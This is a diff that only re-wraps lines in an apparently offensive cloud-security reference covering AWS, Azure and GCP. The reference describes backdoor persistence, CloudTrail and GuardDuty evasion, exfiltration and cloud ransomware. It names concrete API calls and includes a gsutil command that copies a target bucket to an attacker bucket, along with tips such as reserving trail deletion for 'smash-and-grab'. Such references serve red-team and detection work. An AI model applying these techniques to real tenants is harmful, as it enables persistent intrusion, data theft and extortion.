@@ -48,7 +48,9 @@ Automates multiple persistence techniques:
 
 ### JavaGhost Threat Actor (2024-2025)
 
-Evolved techniques: create IAM roles with cross-account trust → use `GetFederationToken` for console access → enable all 13 disabled AWS regions to evade regional security controls.
+Evolved techniques: create IAM roles with cross-account trust → use
+`GetFederationToken` for console access → enable all 13 disabled AWS regions to
+evade regional security controls.
 
 ---
 
@@ -56,15 +58,22 @@ Evolved techniques: create IAM roles with cross-account trust → use `GetFedera
 
 ### Restricted Administrative Units (Datadog, 2024-2025)
 
-Place backdoor account in a **restricted management Administrative Unit** where tenant-level Global Administrators cannot modify, delete, or reset its password. Combined with hidden membership AUs → **undeletable backdoor account with invisible administrative power.**
+Place backdoor account in a **restricted management Administrative Unit** where
+tenant-level Global Administrators cannot modify, delete, or reset its password.
+Combined with hidden membership AUs → **undeletable backdoor account with
+invisible administrative power.**
 
 ### Application/SP Credential Injection
 
-Add new client secrets (expiration up to year 2299!) to existing Entra ID applications. Once the SP has `Directory.ReadWrite.All` with tenant-wide admin consent → autonomous persistent access.
+Add new client secrets (expiration up to year 2299!) to existing Entra ID
+applications. Once the SP has `Directory.ReadWrite.All` with tenant-wide admin
+consent → autonomous persistent access.
 
 ### Federation Backdoor
 
-AADInternals `ConvertTo-AADIntBackdoor` → adds attacker-controlled federated domain → any-user impersonation indefinitely. Survives password resets and MFA changes.
+AADInternals `ConvertTo-AADIntBackdoor` → adds attacker-controlled federated
+domain → any-user impersonation indefinitely. Survives password resets and MFA
+changes.
 
 ---
 
@@ -72,65 +81,89 @@ AADInternals `ConvertTo-AADIntBackdoor` → adds attacker-controlled federated d
 
 ### Service Account Key Injection
 
-`iam.serviceAccountKeys.create` → download JSON key → persistent auth. Keys have NO expiration by
-default. Visible in IAM console but easily lost among legitimate keys. Red Canary (2025) found that
+`iam.serviceAccountKeys.create` → download JSON key → persistent auth. Keys have
+NO expiration by
+default. Visible in IAM console but easily lost among legitimate keys. Red
+Canary (2025) found that
 fixing this in existing environments causes severe disruption.
 
 ### HMAC Key Creation — The Unauditable Credential (Vectra AI/Kat Traxler)
 
-`storage.hmacKeys.create` creates S3-interop credentials tied to a SA. Critical evasion properties:
-**no admin API exists to list all HMAC keys across a project**. HMAC key creation by user accounts
-is **not logged in audit logs**. Keys persist indefinitely. Even if the SA key is rotated, the
-HMAC key remains valid. This is the most persistent and least detectable GCP credential type.
+`storage.hmacKeys.create` creates S3-interop credentials tied to a SA. Critical
+evasion properties:
+**no admin API exists to list all HMAC keys across a project**. HMAC key
+creation by user accounts
+is **not logged in audit logs**. Keys persist indefinitely. Even if the SA key
+is rotated, the
+HMAC key remains valid. This is the most persistent and least detectable GCP
+credential type.
 
 ### Cloud Shell Backdoor
 
-Modify `$HOME/.bashrc` or `$HOME/.customize_environment` → executes every Cloud Shell login.
-Home dir persists 120 days. **Completely invisible to org security monitoring** — no centralized
-logs, can't list Cloud Shell instances, no network monitoring. `.customize_environment` is
-especially dangerous: runs at every Cloud Shell startup, all TCP ports are open outbound, and
+Modify `$HOME/.bashrc` or `$HOME/.customize_environment` → executes every Cloud
+Shell login.
+Home dir persists 120 days. **Completely invisible to org security monitoring**
+— no centralized
+logs, can't list Cloud Shell instances, no network monitoring.
+`.customize_environment` is
+especially dangerous: runs at every Cloud Shell startup, all TCP ports are open
+outbound, and
 the script can download and execute arbitrary payloads from the internet.
 
 ### SA IAM Policy Backdoor
 
-Grant `roles/iam.serviceAccountTokenCreator` to attacker on target SA. Subtle single binding change.
-Detection: `google.iam.admin.v1.SetIAMPolicy` in Admin Audit Logs. Stratus Red Team provides
+Grant `roles/iam.serviceAccountTokenCreator` to attacker on target SA. Subtle
+single binding change.
+Detection: `google.iam.admin.v1.SetIAMPolicy` in Admin Audit Logs. Stratus Red
+Team provides
 emulation: `gcp.persistence.backdoor-service-account-policy`.
 
 ### OAuth Token/Credential Theft
 
-Steal `$HOME/.config/gcloud/` and `$HOME/.gsutil/credstore2` → refresh tokens remain valid until
+Steal `$HOME/.config/gcloud/` and `$HOME/.gsutil/credstore2` → refresh tokens
+remain valid until
 explicitly revoked, survive password changes.
 
 ### SA Self-Key-Creation Evasion (Red Canary, 2025)
 
-When a SA creates a new key for itself and the original key is deleted, the new key remains valid
-because the derived access token persists independently. Credential revocation does not immediately
-take effect — the window between revocation and actual invalidation allows continued access.
+When a SA creates a new key for itself and the original key is deleted, the new
+key remains valid
+because the derived access token persists independently. Credential revocation
+does not immediately
+take effect — the window between revocation and actual invalidation allows
+continued access.
 
 ### Cloud Function Timer Trigger
 
-Deploy function with Cloud Scheduler → periodic execution with SA permissions for C2 or cred refresh.
+Deploy function with Cloud Scheduler → periodic execution with SA permissions
+for C2 or cred refresh.
 
 ### Compute Startup Script Backdoor
 
-Modify `startup-script` in instance or project metadata → runs as root on every boot.
-Project-level startup script runs on all new VMs. **Audit logs do NOT log startup script content**
-(Praetorian) — only the metadata modification event is visible, not what the script does.
+Modify `startup-script` in instance or project metadata → runs as root on every
+boot.
+Project-level startup script runs on all new VMs. **Audit logs do NOT log
+startup script content**
+(Praetorian) — only the metadata modification event is visible, not what the
+script does.
 
 ### External User Invitation
 
-`resourcemanager.projects.setIamPolicy` → grant attacker's personal Google account direct project
-access. If org policy `iam.allowedPolicyMemberDomains` is not set, any Gmail address works.
+`resourcemanager.projects.setIamPolicy` → grant attacker's personal Google
+account direct project
+access. If org policy `iam.allowedPolicyMemberDomains` is not set, any Gmail
+address works.
 
 ### Org Policy Manipulation
 
-`orgpolicy.policy.set` → disable `iam.allowedPolicyMemberDomains`, `iam.disableServiceAccountKeyCreation`,
+`orgpolicy.policy.set` → disable `iam.allowedPolicyMemberDomains`,
+`iam.disableServiceAccountKeyCreation`,
 `compute.requireShieldedVm` → weaken security posture persistently.
 
 ### Deployment Manager Persistent Backdoor
 
-Create Deployment Manager deployment that maintains IAM bindings → even if binding is manually removed,
+Create Deployment Manager deployment that maintains IAM bindings → even if
+binding is manually removed,
 next deployment update restores it (IaC drift).
 
 ---
@@ -139,22 +172,30 @@ next deployment update restores it (IaC drift).
 
 ### Audit Log Structure
 
-Admin Activity logs are always on, cannot be disabled — this is GCP's advantage over AWS/Azure.
-However, **Data Access logs are OFF by default** for all services except BigQuery. Without them:
-`storage.objects.get`, `bigquery.tables.getData`, secrets access, and similar read operations are
+Admin Activity logs are always on, cannot be disabled — this is GCP's advantage
+over AWS/Azure.
+However, **Data Access logs are OFF by default** for all services except
+BigQuery. Without them:
+`storage.objects.get`, `bigquery.tables.getData`, secrets access, and similar
+read operations are
 completely invisible.
 
 ### GCS Forensic Indistinguishability (Mitiga)
 
-All GCS file access operations are logged as a single `objects.get` event — download, copy, metadata
-read, and preview are forensically indistinguishable. Even with `detailedAuditLoggingMode` enabled,
-you cannot differentiate between a user previewing a file and a bulk exfiltration operation. This is
+All GCS file access operations are logged as a single `objects.get` event —
+download, copy, metadata
+read, and preview are forensically indistinguishable. Even with
+`detailedAuditLoggingMode` enabled,
+you cannot differentiate between a user previewing a file and a bulk
+exfiltration operation. This is
 a fundamental forensic limitation of GCP storage logging.
 
 ### IAM Log Delays
 
-IAM audit logs can take **1 hour to 1 day** to appear in Cloud Logging. GCS usage logs use CSV
-format (not JSON), requiring custom parsers and are delivered to a designated bucket with significant
+IAM audit logs can take **1 hour to 1 day** to appear in Cloud Logging. GCS
+usage logs use CSV
+format (not JSON), requiring custom parsers and are delivered to a designated
+bucket with significant
 delay. Real-time detection of IAM changes is unreliable.
 
 ### Evasion Techniques
@@ -165,7 +206,8 @@ delay. Real-time detection of IAM changes is unreliable.
 - SA impersonation → on permission-denied reads, caller identity may be redacted
 - Exploit lack of VPC Flow Logs in certain configurations
 - HMAC keys → unauditable credential creation (see persistence section)
-- Serial port C2 channel → `getSerialPortOutput()` API enables bidirectional data transfer
+- Serial port C2 channel → `getSerialPortOutput()` API enables bidirectional
+  data transfer
   from VMs as a control plane operation that bypasses network firewalls entirely (Mitiga)
 
 ### Additional Azure Persistence
@@ -192,28 +234,43 @@ delay. Real-time detection of IAM changes is unreliable.
 ### CloudTrail Evasion Hierarchy (Least to Most Detectable)
 
 **1. Event Selector Manipulation (Stealthiest)**
-`PutEventSelectors` → set `includeManagementEvents: false` or `readWriteType: ReadOnly`. Trail appears active but stops logging write events. Only the PutEventSelectors call itself is logged.
+`PutEventSelectors` → set `includeManagementEvents: false` or `readWriteType:
+ReadOnly`. Trail appears active but stops logging write events. Only the
+PutEventSelectors call itself is logged.
 
 **2. S3 Lifecycle Shadow Deletes**
-Deploy lifecycle policies on CloudTrail S3 bucket → objects automatically expire/delete without generating `DeleteObject` events. Logs appear to simply "disappear."
+Deploy lifecycle policies on CloudTrail S3 bucket → objects automatically
+expire/delete without generating `DeleteObject` events. Logs appear to simply
+"disappear."
 
 **3. Policy Whitespace Padding**
-Pad IAM policy documents to 102,401-131,072 characters → CloudTrail logs `requestParameters too large` with `omitted: true` → actual policy content is hidden from investigators.
+Pad IAM policy documents to 102,401-131,072 characters → CloudTrail logs
+`requestParameters too large` with `omitted: true` → actual policy content is
+hidden from investigators.
 
 **4. StopLogging / DeleteTrail (Least Stealthy)**
-Direct trail disable/deletion. GuardDuty alerts immediately. Use only for smash-and-grab operations.
+Direct trail disable/deletion. GuardDuty alerts immediately. Use only for
+smash-and-grab operations.
 
 ### GuardDuty Bypass Evolution
 
-**SneakyEndpoints (Classic Bypass):** Route stolen EC2 credentials through VPC Endpoints on attacker infrastructure → avoid `InstanceCredentialExfiltration.OutsideAWS` finding. **Becoming unreliable** — GuardDuty expanded monitoring to 26+ services by mid-2025.
+**SneakyEndpoints (Classic Bypass):** Route stolen EC2 credentials through VPC
+Endpoints on attacker infrastructure → avoid
+`InstanceCredentialExfiltration.OutsideAWS` finding. **Becoming unreliable** —
+GuardDuty expanded monitoring to 26+ services by mid-2025.
 
-**User-Agent Manipulation:** GuardDuty triggers PenTest findings based on Kali/Parrot User-Agent strings. Changing UA avoids this specific detection class.
+**User-Agent Manipulation:** GuardDuty triggers PenTest findings based on
+Kali/Parrot User-Agent strings. Changing UA avoids this specific detection
+class.
 
-**DNS over HTTPS:** Evade network-level DNS monitoring by routing queries through DoH.
+**DNS over HTTPS:** Evade network-level DNS monitoring by routing queries
+through DoH.
 
-**Region Enablement Evasion (JavaGhost):** Enable disabled AWS regions (13 opt-in regions) → deploy resources where security monitoring may not exist.
+**Region Enablement Evasion (JavaGhost):** Enable disabled AWS regions (13
+opt-in regions) → deploy resources where security monitoring may not exist.
 
-**Organization Departure:** `organizations:LeaveOrganization` → strips centralized SCPs, removes visibility from management account.
+**Organization Departure:** `organizations:LeaveOrganization` → strips
+centralized SCPs, removes visibility from management account.
 
 ### CloudTrail Blind Spots
 
@@ -233,10 +290,12 @@ Some AWS actions are NOT logged in CloudTrail by default:
 
 Azure logging has inherent gaps attackers exploit:
 
-- **Ingestion delays:** Events can take minutes to hours to appear in Log Analytics
+- **Ingestion delays:** Events can take minutes to hours to appear in Log
+  Analytics
 - **Service outages:** Logging infrastructure itself can fail
 - **Undocumented operations:** Some API calls may not generate audit events
-- **Token-based access:** Direct API calls with stolen tokens may bypass some audit points
+- **Token-based access:** Direct API calls with stolen tokens may bypass some
+  audit points
 
 ### Specific Evasion Techniques
 
@@ -252,51 +311,77 @@ Azure logging has inherent gaps attackers exploit:
 
 ### AWS Exfiltration
 
-**EBS Snapshot Sharing** — `ec2:ModifySnapshotAttribute` → share full disk image to attacker account. Contains all data including credentials, keys, databases.
+**EBS Snapshot Sharing** — `ec2:ModifySnapshotAttribute` → share full disk image
+to attacker account. Contains all data including credentials, keys, databases.
 
-**S3 Replication** — `s3:PutReplicationConfiguration` → replicate bucket contents to attacker-controlled bucket. Creates logging gap when data events aren't monitored on the source.
+**S3 Replication** — `s3:PutReplicationConfiguration` → replicate bucket
+contents to attacker-controlled bucket. Creates logging gap when data events
+aren't monitored on the source.
 
-**S3 Server Access Logs as Covert Channel** — Encode data in request parameters (key names, User-Agent headers) → logged even for denied requests → bypasses IAM data perimeter conditions.
+**S3 Server Access Logs as Covert Channel** — Encode data in request parameters
+(key names, User-Agent headers) → logged even for denied requests → bypasses IAM
+data perimeter conditions.
 
-**RDS Snapshot Sharing** — `rds:ModifyDBSnapshotAttribute` → share database snapshot to attacker account.
+**RDS Snapshot Sharing** — `rds:ModifyDBSnapshotAttribute` → share database
+snapshot to attacker account.
 
-**AMI Sharing** — `ec2:ModifyImageAttribute` → share machine images containing sensitive data or credentials.
+**AMI Sharing** — `ec2:ModifyImageAttribute` → share machine images containing
+sensitive data or credentials.
 
-**Lambda Invoke to External** — Lambda function makes HTTPS calls to attacker-controlled endpoints carrying exfiltrated data.
+**Lambda Invoke to External** — Lambda function makes HTTPS calls to
+attacker-controlled endpoints carrying exfiltrated data.
 
 ### Azure Exfiltration
 
-**Storage Account Key Theft** — `listKeys` API → shared key provides full storage account access → download everything.
+**Storage Account Key Theft** — `listKeys` API → shared key provides full
+storage account access → download everything.
 
-**SAS Token Generation** — Generate long-lived Shared Access Signatures for persistent data access.
+**SAS Token Generation** — Generate long-lived Shared Access Signatures for
+persistent data access.
 
-**Public Container Brute-Force** — MicroBurst `Invoke-EnumerateAzureBlobs` to discover publicly accessible containers.
+**Public Container Brute-Force** — MicroBurst `Invoke-EnumerateAzureBlobs` to
+discover publicly accessible containers.
 
-**Blob Storage as C2** — Malware polls for command blobs via HEAD/GET requests that blend with legitimate Azure traffic.
+**Blob Storage as C2** — Malware polls for command blobs via HEAD/GET requests
+that blend with legitimate Azure traffic.
 
 ### GCP Exfiltration
 
-**GCS Bucket Exfil** — `gsutil -m cp -r gs://target-bucket/ gs://attacker-bucket/` if attacker has
-storage.objects.get. Cross-project copy if org policy `storage.restrictCrossProjectDataTransfer` not set.
+**GCS Bucket Exfil** — `gsutil -m cp -r gs://target-bucket/
+gs://attacker-bucket/` if attacker has
+storage.objects.get. Cross-project copy if org policy
+`storage.restrictCrossProjectDataTransfer` not set.
 
-**BigQuery Exfil** — `bq extract` to attacker-controlled GCS bucket or `bq cp` to attacker project dataset.
-BigQuery Data Access logs must be explicitly enabled — off by default. Million-row exports invisible without them.
+**BigQuery Exfil** — `bq extract` to attacker-controlled GCS bucket or `bq cp`
+to attacker project dataset.
+BigQuery Data Access logs must be explicitly enabled — off by default.
+Million-row exports invisible without them.
 
-**Compute Disk Snapshot Sharing** — `gcloud compute snapshots create` → share to external project → mount
-and read offline. Bypasses all network controls. Viewer + `compute.snapshots.create` sufficient.
+**Compute Disk Snapshot Sharing** — `gcloud compute snapshots create` → share to
+external project → mount
+and read offline. Bypasses all network controls. Viewer +
+`compute.snapshots.create` sufficient.
 
-**Cloud SQL Export** — `gcloud sql export sql` to attacker-controlled GCS bucket. Requires `cloudsql.instances.export`
+**Cloud SQL Export** — `gcloud sql export sql` to attacker-controlled GCS
+bucket. Requires `cloudsql.instances.export`
 which is included in Editor role. Export is logged but not alerted by default.
 
-**Pub/Sub Message Siphoning** — Create additional subscription on target topic → messages delivered to both
-legitimate consumer and attacker subscription. If attacker has `pubsub.subscriptions.create` on the topic.
+**Pub/Sub Message Siphoning** — Create additional subscription on target topic →
+messages delivered to both
+legitimate consumer and attacker subscription. If attacker has
+`pubsub.subscriptions.create` on the topic.
 
-**DWD-Based Exfil** — SA with Domain-Wide Delegation → impersonate users → Gmail API `messages.list` + `messages.get`
-→ bulk email exfiltration. Drive API `files.list` + `files.get` → bulk document exfiltration. No MFA, no user-visible
-login event. Appears as service account activity in Workspace Admin logs, not user activity.
+**DWD-Based Exfil** — SA with Domain-Wide Delegation → impersonate users → Gmail
+API `messages.list` + `messages.get`
+→ bulk email exfiltration. Drive API `files.list` + `files.get` → bulk document
+exfiltration. No MFA, no user-visible
+login event. Appears as service account activity in Workspace Admin logs, not
+user activity.
 
-**Detection gaps:** GCP Data Access audit logs are OFF by default for most services. Without explicitly enabling
-them, storage reads, BigQuery queries, and Pub/Sub consumption are invisible. Admin Activity logs (always on)
+**Detection gaps:** GCP Data Access audit logs are OFF by default for most
+services. Without explicitly enabling
+them, storage reads, BigQuery queries, and Pub/Sub consumption are invisible.
+Admin Activity logs (always on)
 capture management operations but not data plane activity.
 
 ---
@@ -305,25 +390,33 @@ capture management operations but not data plane activity.
 
 ### Variant 1: SSE-KMS Default Key
 
-Schedule KMS key deletion (7-day minimum) → re-encrypt objects with the key → after deletion, data is permanently unrecoverable.
+Schedule KMS key deletion (7-day minimum) → re-encrypt objects with the key →
+after deletion, data is permanently unrecoverable.
 
 ### Variant 2: SSE-C (Codefinger — January 2025)
 
-Re-encrypt S3 objects using Server-Side Encryption with Customer-Provided Keys. AWS does NOT store the key — only logs an irreversible HMAC. Combined with 7-day lifecycle deletion policies → **permanently unrecoverable data.** Most dangerous variant.
+Re-encrypt S3 objects using Server-Side Encryption with Customer-Provided Keys.
+AWS does NOT store the key — only logs an irreversible HMAC. Combined with 7-day
+lifecycle deletion policies → **permanently unrecoverable data.** Most dangerous
+variant.
 
-Rhino Security Labs demonstrated SSE-KMS cross-account variant: **100GB (~2000 files) encrypted in under 2 minutes.**
+Rhino Security Labs demonstrated SSE-KMS cross-account variant: **100GB (~2000
+files) encrypted in under 2 minutes.**
 
 ### Variant 3: Exfiltrate-and-Delete (Bling Libra)
 
-Download all bucket contents → delete originals → demand ransom for return. Traditional ransomware pattern applied to cloud storage.
+Download all bucket contents → delete originals → demand ransom for return.
+Traditional ransomware pattern applied to cloud storage.
 
 ### Variant 4: Imported Key Material (BYOK)
 
-Import attacker-controlled key material to KMS → encrypt with imported key → delete key material → data locked.
+Import attacker-controlled key material to KMS → encrypt with imported key →
+delete key material → data locked.
 
 ### Variant 5: External Key Store (XKS)
 
-Use external key store integration to encrypt with keys controlled by attacker infrastructure.
+Use external key store integration to encrypt with keys controlled by attacker
+infrastructure.
 
 ---
 
@@ -331,15 +424,21 @@ Use external key store integration to encrypt with keys controlled by attacker i
 
 ### Subdomain Takeover via Dangling DNS
 
-Organization deletes cloud resource (S3, CloudFront, Azure Web App) but forgets DNS record → attacker claims the resource.
+Organization deletes cloud resource (S3, CloudFront, Azure Web App) but forgets
+DNS record → attacker claims the resource.
 
-**Vulnerable AWS services:** S3 (bucket name in CNAME), CloudFront (.cloudfront.net), Elastic Beanstalk, EC2 public IPs, API Gateway custom domains.
+**Vulnerable AWS services:** S3 (bucket name in CNAME), CloudFront
+(.cloudfront.net), Elastic Beanstalk, EC2 public IPs, API Gateway custom
+domains.
 
-**Vulnerable Azure services:** Azure Websites (.azurewebsites.net), Cloud Services (.cloudapp.net), Traffic Manager, Azure Front Door, Azure CDN.
+**Vulnerable Azure services:** Azure Websites (.azurewebsites.net), Cloud
+Services (.cloudapp.net), Traffic Manager, Azure Front Door, Azure CDN.
 
 ### Route53 NS Record Takeover (Form3 Research)
 
-Discovered NS record subdomain takeover technique **bypassing Route53's dangling delegation protection** by creating a zone for the parent domain rather than the subdomain directly.
+Discovered NS record subdomain takeover technique **bypassing Route53's dangling
+delegation protection** by creating a zone for the parent domain rather than the
+subdomain directly.
 
 ### Network-Level Exploitation
 
